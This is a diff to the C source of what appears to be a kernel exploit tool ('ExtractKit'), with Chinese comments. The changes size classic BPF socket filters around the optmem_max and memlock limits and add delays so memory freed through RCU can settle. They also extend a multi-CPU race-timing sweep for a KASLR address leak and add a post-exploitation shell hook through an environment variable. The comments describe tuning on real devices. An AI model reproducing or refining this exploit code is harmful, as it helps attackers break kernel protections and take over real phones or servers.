@@ -370,12 +370,14 @@ static int probe_filter_size(unsigned int n, unsigned int *errno_out)
     return 0;
 }
 
+static unsigned int g_filter_cap;
+
 static void probe_env(void)
 {
     static struct sock_filter ret1[1] = { { BPF_RET | BPF_K, 0, 0, 0xffffffffU } };
     long before, hard, after;
     struct rlimit rl;
-    int fd, e_af = 0, e_ret1 = 0, e_big = -1;
+    int fd, e_af = 0, e_ret1 = 0;
     unsigned int e = 0;
 
     /* BPF 程序按页计入 memcg / memlock。9.684 真机读数：memlock 软上限 64 KiB、
@@ -396,26 +398,29 @@ static void probe_env(void)
         e_ret1 = attach_filter_n(fd, ret1, 1);
         close(fd);
     }
-    if (probe_filter_size(BPF_MAXINSNS, &e) == 0)
-        e_big = (int)e;
-    printf("[*] probe af_inet=%d filter1=%d filter4096=%d\n", e_af, e_ret1,
-           e_big);
+    /* 9.686（ExtractKit）：单 socket 能挂多长的 classic BPF，闸不是 RLIMIT_MEMLOCK
+     * 而是 net.core.optmem_max —— 6.6 的 __sk_attach_prog 算 fsize = len*8 + 80，
+     * 与 sysctl_optmem_max 比较后返回 ENOMEM（本机 20480 ⇒ 上限 2550 条）。
+     * 9.685 的阶梯探测每个失败档都会先向 memlock 计入再经 RCU 释放，把后续探测
+     * 全污染，真机上因此只挑到 512 条。这里按 optmem 算上限，只探一次。 */
     {
-        static const unsigned int ladder[9] = {
-            512, 1024, 1536, 1792, 2048, 2560, 3072, 3584, 4096
-        };
-        unsigned int l;
+        long optmem = read_long_file("/proc/sys/net/core/optmem_max");
+        long cap = BPF_MAXINSNS;
+        int e_cap = -1;
 
-        printf("[*] filter ladder:");
-        for (l = 0; l < 9; l++) {
-            unsigned int le = 0;
-
-            if (probe_filter_size(ladder[l], &le) != 0)
-                printf(" %u=alloc_fail", ladder[l]);
-            else
-                printf(" %u=%u", ladder[l], le);
+        if (optmem > 80) {
+            cap = (optmem - 80) / 8;
+            if (cap > (long)BPF_MAXINSNS)
+                cap = BPF_MAXINSNS;
+            if (cap < (long)HOT_MIN_INSNS)
+                cap = HOT_MIN_INSNS;
         }
-        printf("\n");
+        g_filter_cap = (unsigned int)cap;
+        if (probe_filter_size(g_filter_cap, &e) == 0)
+            e_cap = (int)e;
+        printf("[*] probe af_inet=%d filter1=%d filter_cap=%u err=%d"
+               " optmem=%ld\n",
+               e_af, e_ret1, g_filter_cap, e_cap, optmem);
     }
     printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%ld"
            " rmem_max=%ld somaxconn=%ld jit_limit=%ld\n",
@@ -870,10 +875,12 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs,
  * 环境变量 UAR_FILTER_INSNS 可强制指定长度（调试用）。 */
 static unsigned int pick_hot_insns(unsigned int x_divs)
 {
-    static const unsigned int cand[] = { 4096, 3584, 3072, 2560, 2048,
-                                         1792, 1536, 1280, 1024, 768, 512 };
     const char *env = getenv("UAR_FILTER_INSNS");
-    unsigned int want = 0, i;
+    static const unsigned int frac_num[5] = { 1, 3, 2, 1, 1 };
+    static const unsigned int frac_den[5] = { 1, 4, 2, 3, 4 };
+    unsigned int cand[8];
+    unsigned int ncand = 0, want = 0, i;
+    unsigned int cap = g_filter_cap != 0U ? g_filter_cap : BPF_MAXINSNS;
 
     if (env != NULL) {
         long v = strtol(env, NULL, 10);
@@ -881,7 +888,28 @@ static unsigned int pick_hot_insns(unsigned int x_divs)
         if (v >= (long)HOT_MIN_INSNS && v <= (long)BPF_MAXINSNS)
             want = (unsigned int)v;
     }
-    for (i = 0; i < sizeof(cand) / sizeof(cand[0]); i++) {
+    /* 候选从 optmem 上限往下取，不再试必然 ENOMEM 的档：失败档会先向 memlock
+     * 计入再经 RCU 释放，把紧跟着的探测一起拖垮（9.685 真机只挑到 512 条）。 */
+    for (i = 0; i < 5U; i++) {
+        unsigned int n = (unsigned int)(((unsigned long long)cap *
+                                        frac_num[i]) /
+                                       frac_den[i]);
+        unsigned int k;
+        bool dup = false;
+
+        if (n > BPF_MAXINSNS)
+            n = BPF_MAXINSNS;
+        if (n < HOT_MIN_INSNS)
+            n = HOT_MIN_INSNS;
+        for (k = 0; k < ncand; k++)
+            if (cand[k] == n)
+                dup = true;
+        if (!dup)
+            cand[ncand++] = n;
+    }
+    /* 程序按页计入 memlock、释放走 RCU：先让前面探测的额度落下去再挑。 */
+    usleep(200000);
+    for (i = 0; i < ncand; i++) {
         unsigned int n = want != 0U ? want : cand[i];
         struct sock_filter *prog;
         int fd, err;
@@ -902,6 +930,7 @@ static unsigned int pick_hot_insns(unsigned int x_divs)
             return n;
         if (want != 0U)
             break;
+        usleep(120000);
     }
     return 0;
 }
@@ -1198,7 +1227,7 @@ out:
 /* 9.683（ExtractKit）: 门禁取证。384 组静默失败时无法判断卡在哪一道门，这里每组
  * 失败打一行原因码：前 GATE_LOG_HEAD 组全打，之后每 32 组打一次。只写 stderr，
  * 不参与任何判定。 */
-static unsigned int g_gate_misses;
+static unsigned int g_gate_misses, g_gate_usable;
 static unsigned int g_leak_tries, g_leak_err, g_leak_nohazard;
 #define GATE_LOG_HEAD 8U
 static void gate_log(unsigned int attempt, int err, bool morphed,
@@ -1209,6 +1238,9 @@ static void gate_log(unsigned int attempt, int err, bool morphed,
                      bool infl_at_v, bool l_before_v)
 {
     unsigned int n = g_gate_misses++;
+
+    if (usable_gate)
+        g_gate_usable++;
 
     if (n >= GATE_LOG_HEAD && (n & 31U) != 0)
         return;
@@ -1987,7 +2019,7 @@ int main(int argc, char **argv)
         for (;;)
             pause();
     }
-    if (resolve_manager() != 0)
+    if (getenv("UAR_POST_SH") == NULL && resolve_manager() != 0)
         sb_log("[*] manager resolve failed pkg=%s\n", g_mgr_pkg);
 
     /* Stage A: KASLR leak — sweep the timing knobs over all 4 CPU
@@ -2012,6 +2044,9 @@ int main(int argc, char **argv)
             sweep_max = (unsigned int)sv;
     }
 
+    printf("[*] leak schedule: 16 delays x 5 leads x 4 qlags x 3 vlags x 4"
+           " cpu rotations, max=%u, filter=%u insns\n",
+           sweep_max, g_hot_insns);
     for (i = 0; i < sweep_max && !stopping(); i++) {
         int oc = old_cpu, mc = morph_cpu, vc = v_cpu, qc = q_cpu;
         int rot = i & 3;
@@ -2038,9 +2073,9 @@ int main(int argc, char **argv)
             qc = v_cpu;
         }
         if ((i & 31U) == 0)
-            printf("[*] leak sweep %u (delay=%u lead=%" PRIu64
+            printf("[*] leak sweep %u/%u (delay=%u lead=%" PRIu64
                    " qlag=%" PRIu64 " vlag=%" PRIu64 ")\n",
-                   i, delay, lead, qlag, vlag);
+                   i, sweep_max, delay, lead, qlag, vlag);
         if (run_leak_stage(&lst, i,
                            &(struct race_cfg){
                                .delay_us = delay,
@@ -2064,9 +2099,9 @@ int main(int argc, char **argv)
     }
     if (!leaked)
         printf("[!] leak sweep exhausted: tries=%u race_err=%u no_hazard=%u "
-               "max=%u gate_miss=%u\n",
+               "max=%u gate_miss=%u usable=%u\n",
                g_leak_tries, g_leak_err, g_leak_nohazard, sweep_max,
-               g_gate_misses);
+               g_gate_misses, g_gate_usable);
     }
     if (!leaked) {
         printf("LEAK_FAIL\n");
